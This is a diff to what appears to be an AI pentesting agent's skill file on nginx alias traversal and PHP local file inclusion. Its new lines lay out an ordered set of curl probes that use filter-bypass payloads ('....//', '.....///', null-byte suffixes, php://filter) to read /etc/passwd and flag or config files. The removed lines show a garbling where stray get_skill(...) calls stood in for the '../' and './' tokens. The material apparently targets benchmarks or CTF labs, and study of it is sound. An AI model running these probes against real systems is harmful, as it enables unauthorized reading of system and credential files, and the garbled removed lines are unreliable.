@@ -70,7 +70,7 @@ Distinct from PHP-parameter LFI: the vulnerability lives in the nginx config, no
 - A path `/prefix` (no trailing slash) returns 301 redirecting to `/prefix/` — canonical signature of `location /prefix` (no slash) with a separate `location /prefix/` (with slash)
 - Static assets served under a path prefix (`/static`, `/assets`, `/images`, `/admin`, `/files`, `/uploads`)
 
-**Exploit pattern** — append get_skill("dcp-web-overview") DIRECTLY after the prefix (no slash between):
+**Exploit pattern** — append `../` DIRECTLY after the prefix (no slash between):
 
 ```bash
 # For each prefix discovered in recon (gobuster/ffuf or 301-redirect probe):
@@ -248,16 +248,16 @@ Probe in this exact order. The first probe that returns content reveals the prot
 
 ```bash
 # Probe A — single-pattern strip filter (`str_replace('../', '', $in)`)?
-# If only one pattern is stripped, `....//` collapses to get_skill("dcp-web-overview") after one removal pass.
+# If only one pattern is stripped, `....//` collapses to `../` after one removal pass.
 curl -s "http://<TARGET>/<PARAM>?<KEY>=....//....//....//etc/passwd" -o /tmp/lfi_a.txt
 grep -c 'root:' /tmp/lfi_a.txt   # >=1 → Probe A wins; continue with path bypass
 
 # Probe A2 — sequential multi-pattern strip (`str_replace(['../', './', '..\\', '.\\'], '', $in)`)?
 # When Probe A returns empty or "Post not found"-style blocked response, the filter is
 # likely an ARRAY of patterns applied SEQUENTIALLY (each pattern sees the residue of
-# the previous pattern's removal). `....//` fails because pass-1 leaves get_skill("dcp-web-lfi") which
-# pass-2 catches. Use `.....///` (5 dots + 3 slashes) — pass-1 removes get_skill("dcp-web-overview") at offset 3
-# leaving `...//`, pass-2 removes get_skill("dcp-web-lfi") at offset 2 leaving get_skill("dcp-web-overview"), passes 3/4 (backslash
+# the previous pattern's removal). `....//` fails because pass-1 leaves `./` which
+# pass-2 catches. Use `.....///` (5 dots + 3 slashes) — pass-1 removes `../` at offset 3
+# leaving `...//`, pass-2 removes `./` at offset 2 leaving `../`, passes 3/4 (backslash
 # variants) find nothing.
 curl -s "http://<TARGET>/<PARAM>?<KEY>=.....///.....///.....///etc/passwd" -o /tmp/lfi_a2.txt
 grep -c 'root:' /tmp/lfi_a2.txt   # >=1 → Probe A2 wins; sequential filter confirmed
@@ -274,7 +274,7 @@ curl -s "http://<TARGET>/<PARAM>?<KEY>=php://filter/convert.base64-encode/resour
 
 **Branch by winner:**
 
-- **Probe A wins (single-pattern collapse)** — `....//` strips to get_skill("dcp-web-overview") per stripping pass. Target the flag DIRECTLY: `curl 'http://<TARGET>/<PARAM>?<KEY>=....//....//....//<FLAG_FILE_GUESS>'` where `<FLAG_FILE_GUESS>` comes from the benchmark skill if BENCHMARK_MODE=1, otherwise `/etc/passwd` to confirm primitive then app-config files. Do NOT try wrappers — they will silently fail because `file_exists()` is the gate.
+- **Probe A wins (single-pattern collapse)** — `....//` strips to `../` per stripping pass. Target the flag DIRECTLY: `curl 'http://<TARGET>/<PARAM>?<KEY>=....//....//....//<FLAG_FILE_GUESS>'` where `<FLAG_FILE_GUESS>` comes from the benchmark skill if BENCHMARK_MODE=1, otherwise `/etc/passwd` to confirm primitive then app-config files. Do NOT try wrappers — they will silently fail because `file_exists()` is the gate.
 - **Probe A2 wins (sequential array collapse)** — `.....///` survives the cascading multi-pattern strip. Target the flag with the SAME depth as Probe A: `curl 'http://<TARGET>/<PARAM>?<KEY>=.....///.....///.....///<FLAG_FILE_GUESS>'`. Count directories between the include base path and the target file; one `.....///` per level. Wrappers will also silently fail under this filter.
 - **Probe B wins (null-byte)** — append `%00<expected_ext>` (e.g., `%00.png`, `%00.html`) to any path. Works on PHP < 5.3 with magic_quotes_gpc off.
 - **Probe C wins (wrappers accepted)** — proceed to the wrapper escalation list below.
